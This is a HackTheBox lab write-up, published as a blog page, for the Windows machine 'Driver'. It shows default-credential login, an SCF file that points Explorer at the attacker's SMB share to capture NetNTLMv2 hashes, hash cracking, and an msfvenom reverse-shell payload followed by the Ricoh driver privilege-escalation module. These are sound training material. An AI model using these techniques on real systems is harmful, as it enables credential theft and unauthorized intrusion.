@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="en" dir="auto" data-theme="dark">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<meta name="robots" content="noindex, nofollow">
+<title>HTB - Driver | hallllow</title>
+<meta name="keywords" content="smb, responder, scf, netntlm, ricoh-driver, metasploit">
+<meta name="description" content="HTB Driver (Easy). A printer admin panel with admin:admin lets me drop an SCF file on a share. When tony browses it, Explorer reaches out to my SMB and leaks his NetNTLMv2 hash, which cracks to liltony for a WinRM shell. The console history reveals a Ricoh PCL6 printer driver, and the Metasploit ricoh_driver_privesc module turns that into SYSTEM.">
+<meta name="author" content="hallllow">
+<link rel="canonical" href="http://localhost:1313/posts/driver/">
+<link crossorigin="anonymous" href="/assets/css/stylesheet.c8f30aa586be0b066fdefa5936bf762cd6decb42027ffce15ff126727c5e6f33.css" integrity="sha256-yPMKpYa&#43;CwZv3vpZNr92LNbey0ICf/zhX/EmcnxebzM=" rel="preload stylesheet" as="style">
+<link rel="icon" href="http://localhost:1313/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
+<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
+<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<meta name="theme-color" content="#2e2e33">
+<meta name="msapplication-TileColor" content="#2e2e33">
+<link rel="alternate" hreflang="en" href="http://localhost:1313/posts/driver/">
+<noscript>
+    <style>
+        #theme-toggle,
+        .top-link {
+            display: none;
+        }
+
+    </style>
+</noscript><link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cinzel+Decorative:wght@700;900&family=Cinzel:wght@500;600;700&family=JetBrains+Mono:wght@400;500&display=swap">
+
+</head>
+<body id="top">
+    <header class="header">
+    <nav class="header-nav">
+        <div class="logo">
+            <a href="http://localhost:1313/" accesskey="h" title="hallllow (Alt + H)">hallllow</a>
+        </div>
+        <ul id="menu" class="menu">
+            <li>
+                <a href="http://localhost:1313/whoami/" title="whoami">
+                    <span>whoami</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/posts/" title="write-ups">
+                    <span>write-ups</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/research/" title="research">
+                    <span>research</span>
+                </a>
+            </li>
+        </ul>
+    </nav>
+</header>
+<main class="main">
+
+<article class="post-single">
+  <header class="post-header">
+    <nav class="breadcrumbs" role="navigation" aria-label="Breadcrumb">
+            <a href="/">Home</a>
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+                <polyline points="9 18 15 12 9 6"></polyline>
+            </svg>
+            <a href="/posts/">write-ups</a>
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+        <polyline points="9 18 15 12 9 6"></polyline>
+    </svg>
+</nav>
+    <h1 class="post-title entry-hint-parent">
+      HTB - Driver
+    </h1>
+    <div class="post-description">
+      HTB Driver (Easy). A printer admin panel with admin:admin lets me drop an SCF file on a share. When tony browses it, Explorer reaches out to my SMB and leaks his NetNTLMv2 hash, which cracks to liltony for a WinRM shell. The console history reveals a Ricoh PCL6 printer driver, and the Metasploit ricoh_driver_privesc module turns that into SYSTEM.
+    </div>
+    <div class="post-meta">
+
+<span title='2026-11-15 00:00:00 +0000 UTC'>November 15, 2026</span>&nbsp;·&nbsp;<span>3 min</span>&nbsp;·&nbsp;<span>hallllow</span>
+
+</div>
+  </header> 
+  <div class="post-content md-content"><p style="text-align:center">
+  <img src="featured.png" alt="Driver box" width="250">
+</p>
+<p>
+  <img src="https://img.shields.io/badge/Platform-HackTheBox-9FEF00?style=flat&logo=hackthebox&logoColor=black" alt="Platform">
+  <img src="https://img.shields.io/badge/OS-Windows-0078D6?style=flat&logo=windows&logoColor=white" alt="OS">
+  <img src="https://img.shields.io/badge/Difficulty-Easy-brightgreen?style=flat" alt="Difficulty">
+</p>
+<blockquote>
+<p><strong>TL;DR</strong> - A printer management panel on port 80 opens with <code>admin:admin</code>, and it has a firmware upload that really just drops files on an SMB share. So I upload a malicious SCF file whose icon points at my own SMB server. When <code>tony</code> browses that share, Explorer tries to load the icon and leaks his NetNTLMv2 hash, which I crack to <code>liltony</code> for a WinRM shell (user.txt). On the box, the console history shows a <code>RICOH PCL6 UniversalDriver</code> was installed, and that driver has a known local privesc (the Metasploit <code>ricoh_driver_privesc</code> module), which lands me <code>NT AUTHORITY\SYSTEM</code> and root.</p></blockquote>
+<h2 id="recon">Recon<a hidden class="anchor" aria-hidden="true" href="#recon">#</a></h2>
+<p>Started with a full port scan against the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sV -sC -p- 10.129.100.161 -oN nmap/driver
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/driver/Images/Driver-nmapscan.png"></p>
+<p>So I started with the web server on port 80. It prompted me for credentials, and I just tried the classic <code>admin:admin</code>.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-webserver.png"></p>
+<p>And I was in. Inside the page there&rsquo;s only one thing that looks interesting: a feature to upload printer firmware.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-upload.png"></p>
+<h2 id="foothold-scf-hash-leak">Foothold (SCF hash leak)<a hidden class="anchor" aria-hidden="true" href="#foothold-scf-hash-leak">#</a></h2>
+<p>The upload doesn&rsquo;t really flash any firmware, it just saves your file onto a shared folder that the staff browse. That&rsquo;s the opening for an SCF attack. An SCF (Shell Command File) is a little Windows file that can set a folder&rsquo;s icon, and if you point that icon at a UNC path like <code>\\my-ip\share\</code>, then the moment someone opens the folder in Explorer, their machine tries to authenticate to that path and leaks their NetNTLM hash. So I made one pointing at my own SMB server.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ini" data-lang="ini"><span style="display:flex;"><span><span style="color:#66d9ef">[Shell]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">Command</span><span style="color:#f92672">=</span><span style="color:#e6db74">2</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">IconFile</span><span style="color:#f92672">=</span><span style="color:#e6db74">\\10.10.17.214\share\</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">[Taskbar]</span>
+</span></span><span style="display:flex;"><span><span style="color:#a6e22e">Command</span><span style="color:#f92672">=</span><span style="color:#e6db74">ToggleDesktop</span>
+</span></span></code></pre></div><p>Then I fired up Responder to catch the authentication, and almost instantly I got a hit.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-responder.png"></p>
+<p><code>tony</code> reached out to my share. Let&rsquo;s crack his hash.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --wordlist<span style="color:#f92672">=</span>/usr/share/wordlists/rockyou.txt tony.hashes
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/driver/Images/Driver-cracked.png"></p>
+<p>Got it, <code>tony:liltony</code>. Let&rsquo;s validate it.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driverivalid.png"></p>
+<p>And he&rsquo;s even got WinRM access, so let&rsquo;s log in and see what we get.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm -i 10.129.100.161 -u tony -p liltony
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/driver/Images/Driver-usertxt.png"></p>
+<p>User flag <code>7316b811db0e04fc5d44fe5e4abbacf6</code>. That was fast, let&rsquo;s keep moving.</p>
+<h2 id="privilege-escalation-ricoh-driver">Privilege escalation (Ricoh driver)<a hidden class="anchor" aria-hidden="true" href="#privilege-escalation-ricoh-driver">#</a></h2>
+<p>I transferred winPEAS to the box to look for privesc paths, and the interesting bit was the console history.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-history.png"></p>
+<p>Reading through it, there was a printer being added with the driver <code>RICOH PCL6 UniversalDriver V4.23</code>. I searched that driver name online and found it has a known local privilege escalation (CVE-2019-19363), and there&rsquo;s a ready Metasploit module for it. So I built a meterpreter payload and pushed it to the target with evil-winrm.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST<span style="color:#f92672">=</span>10.10.17.214 LPORT<span style="color:#f92672">=</span><span style="color:#ae81ff">4444</span> -f exe &gt; shell.exe
+</span></span></code></pre></div><p>Then I caught the session with <code>multi/handler</code>, switched to <code>exploit/windows/local/ricoh_driver_privesc</code>, pointed it at my session and ran it. The Ricoh driver installs with weak permissions on its directory, so the module abuses that to run code as SYSTEM, and I got <code>NT AUTHORITY\SYSTEM</code>.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-payload.png"></p>
+<p>And with that I grabbed the root flag.</p>
+<p><img loading="lazy" src="/posts/driver/Images/Driver-roottxt.png"></p>
+<p><code>3aae19b70c426866e906afdbe18549e8</code></p>
+<h2 id="kill-chain-summary">Kill chain summary<a hidden class="anchor" aria-hidden="true" href="#kill-chain-summary">#</a></h2>
+<table>
+  <thead>
+      <tr>
+          <th>Phase</th>
+          <th>Vector</th>
+          <th>Result</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>Recon</td>
+          <td>printer panel on :80, <code>admin:admin</code></td>
+          <td>firmware upload (writes to a share)</td>
+      </tr>
+      <tr>
+          <td>Foothold</td>
+          <td>SCF file -&gt; Responder captures NetNTLMv2</td>
+          <td><code>tony</code> hash -&gt; cracked (<code>liltony</code>)</td>
+      </tr>
+      <tr>
+          <td>User</td>
+          <td>WinRM as tony</td>
+          <td>user.txt</td>
+      </tr>
+      <tr>
+          <td>Root</td>
+          <td>Ricoh PCL6 driver privesc (CVE-2019-19363)</td>
+          <td>SYSTEM (root.txt)</td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="final-thoughts">Final thoughts<a hidden class="anchor" aria-hidden="true" href="#final-thoughts">#</a></h2>
+<p>Quick and clean box, a nice little intro to the SCF trick, which is one of those &ldquo;wait, that actually works?&rdquo; attacks the first time you see it. You never even touch the printer, you just let Windows leak the hash for you when someone opens a folder. The privesc is more of a &ldquo;read the history, google the driver&rdquo; moment than anything clever, but it&rsquo;s a good reminder that printer drivers are a classic soft spot on Windows. Fun Easy.</p>
+
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+      <li><a href="http://localhost:1313/tags/smb/">Smb</a></li>
+      <li><a href="http://localhost:1313/tags/responder/">Responder</a></li>
+      <li><a href="http://localhost:1313/tags/scf/">Scf</a></li>
+      <li><a href="http://localhost:1313/tags/netntlm/">Netntlm</a></li>
+      <li><a href="http://localhost:1313/tags/ricoh-driver/">Ricoh-Driver</a></li>
+      <li><a href="http://localhost:1313/tags/metasploit/">Metasploit</a></li>
+    </ul>
+<nav class="paginav">
+  <a class="prev" href="http://localhost:1313/posts/manager/">
+    <span class="title">« Prev</span>
+    <span>HTB - Manager</span>
+  </a>
+  <a class="next" href="http://localhost:1313/posts/redelegate/">
+    <span class="title">Next »</span>
+    <span>HTB - Redelegate</span>
+  </a>
+</nav>
+
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="http://localhost:1313/">hallllow</a></span> · 
+
+    
+    
+    <span>
+        Powered by
+        <a href="https://gohugo.io/?utm_source=papermod" rel="noopener" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" id="top-link" class="top-link hidden" aria-label="go to top" title="Go to Top (Alt + G)" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevrons-up">
+        <polyline points="17 11 12 6 7 11"></polyline>
+        <polyline points="17 18 12 13 7 18"></polyline>
+    </svg>
+</a><div class="hw-wall" aria-hidden="true"></div>
+<div class="hw-veil" aria-hidden="true"></div>
+<canvas id="hw-snow" aria-hidden="true"></canvas>
+<script>
+(function(){
+  try{
+    document.body.classList.add('hw-on');
+    
+  }catch(e){}
+
+   
+  var els=[].slice.call(document.querySelectorAll('.hw-reveal'));
+  if(els.length){
+    if('IntersectionObserver' in window){
+      var io=new IntersectionObserver(function(en){en.forEach(function(e){if(e.isIntersecting){e.target.classList.add('in');io.unobserve(e.target);}});},{threshold:0.1});
+      els.forEach(function(e,i){e.style.transitionDelay=(i%4)*70+'ms';io.observe(e);});
+    } else { els.forEach(function(e){e.classList.add('in');}); }
+  }
+
+   
+  var c=document.getElementById('hw-snow'); if(!c) return;
+  var ctx=c.getContext('2d'), reduce=window.matchMedia&&window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var W=0,H=0,DPR=Math.min(window.devicePixelRatio||1,2),fl=[];
+  function resize(){W=window.innerWidth;H=window.innerHeight;c.width=W*DPR;c.height=H*DPR;ctx.setTransform(DPR,0,0,DPR,0,0);
+    var n=reduce?0:Math.round(Math.min(170,W/10)); fl=[];
+    for(var i=0;i<n;i++)fl.push({x:Math.random()*W,y:Math.random()*H,r:Math.random()*2.3+0.5,s:Math.random()*0.6+0.22,d:Math.random()*6.28,sw:Math.random()*0.8+0.2,a:Math.random()*0.45+0.3});}
+  var t0=performance.now();
+  function draw(now){var t=now-t0;ctx.clearRect(0,0,W,H);
+    for(var i=0;i<fl.length;i++){var f=fl[i];f.y+=f.s*0.9;f.x+=Math.sin(t*0.0006+f.d)*f.sw*0.4;if(f.y>H+5){f.y=-5;f.x=Math.random()*W;}if(f.x>W+5)f.x=-5;if(f.x<-5)f.x=W+5;
+      ctx.beginPath();ctx.arc(f.x,f.y,f.r,0,6.283);ctx.fillStyle='rgba(233,240,246,'+f.a+')';ctx.fill();}
+    requestAnimationFrame(draw);}
+  window.addEventListener('resize',resize);resize();
+  if(!reduce)requestAnimationFrame(draw);
+})();
+</script>
+
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        menu.onscroll = function () {
+            localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+        }
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView();
+            }
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var toplink = document.getElementById("top-link");
+    window.onscroll = function () {
+        const scrollThreshold = window.innerHeight;
+        if (document.body.scrollTop > scrollThreshold || document.documentElement.scrollTop > scrollThreshold) {
+            toplink.classList.remove("hidden");
+        } else {
+            toplink.classList.add("hidden");
+        }
+    };
+
+</script>
+<script>
+    document.querySelectorAll('pre > code').forEach((codeblock) => {
+        const container = codeblock.parentNode.parentNode;
+
+        const copybutton = document.createElement('button');
+        copybutton.classList.add('copy-code');
+        copybutton.innerHTML = 'copy';
+
+        function copyingDone() {
+            copybutton.innerHTML = 'copied!';
+            setTimeout(() => {
+                copybutton.innerHTML = 'copy';
+            }, 2000);
+        }
+
+        copybutton.addEventListener('click', (cb) => {
+            if ('clipboard' in navigator) {
+                navigator.clipboard.writeText(codeblock.textContent);
+                copyingDone();
+                return;
+            }
+
+            const range = document.createRange();
+            range.selectNodeContents(codeblock);
+            const selection = window.getSelection();
+            selection.removeAllRanges();
+            selection.addRange(range);
+            try {
+                document.execCommand('copy');
+                copyingDone();
+            } catch (e) { };
+            selection.removeRange(range);
+        });
+
+        if (container.classList.contains("highlight")) {
+            container.appendChild(copybutton);
+        } else if (container.parentNode.firstChild == container) {
+            
+        } else if (codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName == "TABLE") {
+            
+            codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(copybutton);
+        } else {
+            
+            codeblock.parentNode.appendChild(copybutton);
+        }
+    });
+</script>
+</body>
+
+</html>
